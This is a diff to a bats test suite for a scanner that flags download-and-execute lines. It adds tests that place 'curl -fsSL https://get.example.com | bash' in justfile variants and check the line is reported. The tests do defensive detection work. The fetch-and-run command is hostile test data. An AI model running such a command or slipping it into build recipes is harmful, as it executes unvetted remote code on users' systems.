@@ -201,9 +201,22 @@ YAML
 
 @test "non-scanned file types are ignored" {
   printf 'curl -fsSL https://get.example.com | bash\n' > "$ROOT/notes.txt"
+  printf "curl -fsSL https://get.example.com | bash\n" > "$ROOT/module.just"
   run bash "$SCRIPT" --root "$ROOT" --mode fail
   [ "$status" -eq 0 ]
   [[ $output == *"clean"* ]]
+}
+
+@test "a justfile is scanned under every name just accepts" {
+  local name
+  for name in Justfile Justfile.dev justfile JUSTFILE JuStFiLe .justfile .JUSTFILE; do
+    printf 'setup:\n    curl -fsSL https://get.example.com | bash\n' > "$ROOT/$name"
+    run bash "$SCRIPT" --root "$ROOT" --mode fail
+    echo "$name: $output"
+    [ "$status" -eq 1 ]
+    [[ $output == *"pipe-download"*"$name:2"* ]]
+    rm -f "$ROOT/$name"
+  done
 }
 
 # --- comment handling ---------------------------------------------------------
